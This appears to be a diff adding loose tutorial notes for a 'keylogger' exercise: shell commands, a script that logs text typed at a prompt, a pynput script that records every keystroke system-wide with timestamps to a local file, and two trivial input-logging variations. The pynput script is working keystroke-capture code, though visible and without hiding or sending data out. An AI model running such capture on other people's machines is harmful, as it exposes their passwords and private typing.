@@ -1,0 +1,94 @@
+python3 --version
+
+nano keylogger.py
+print("Simple Keyboard Logger")
+
+while True:
+    text = input("Enter something (type exit to stop): ")
+
+    if text == "exit":
+        break
+
+    with open("log.txt", "a") as file:
+        file.write(text + "\n")
+
+print("Input saved successfully!")
+
+python3 keylogger.py
+
+cat log.txt
+
+
+
+
+or
+
+
+
+
+python3 -m venv venv
+source venv/bin/activate
+pip install pynput
+
+from pynput import keyboard
+from datetime import datetime
+import os
+
+LOG_FILE = "keystrokes_log.txt"
+
+def on_press(key):
+    try:
+        timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S.%f")[:-3]
+        if key == keyboard.Key.enter:
+            log_entry = f"[{timestamp}] ENTER\n"
+        elif key == keyboard.Key.tab:
+            log_entry = f"[{timestamp}] TAB\n"
+        elif key == keyboard.Key.space:
+            log_entry = f"[{timestamp}] SPACE\n"
+        elif key == keyboard.Key.backspace:
+            log_entry = f"[{timestamp}] BACKSPACE\n"
+        elif key == keyboard.Key.esc:
+            print("Logging stopped.")
+            return False
+        else:
+            key_str = str(key).strip("'")
+            log_entry = f"[{timestamp}] {key_str}\n"
+
+        with open(LOG_FILE, "a") as f:
+            f.write(log_entry)
+
+    except Exception as e:
+        print(f"Error logging key: {e}")
+
+print(f"Starting keystroke logger. Logs saved to: {os.path.abspath(LOG_FILE)}")
+print("Press ESC to stop.")
+
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
+
+
+
+python3 logger.py
+
+
+Variation 2: Save multiple inputs with a timestamp
+from datetime import datetime
+
+while True:
+    text = input("Enter text (exit to stop): ")
+
+    if text == "exit":
+        break
+
+    with open("log.txt", "a") as file:
+        time = datetime.now()
+        file.write(str(time) + " : " + text + "\n")
+
+print("Finished")
+
+
+
+Variation 3: Count the number of characters
+text = input("Enter text: ")
+
+print("Total characters:", len(text))
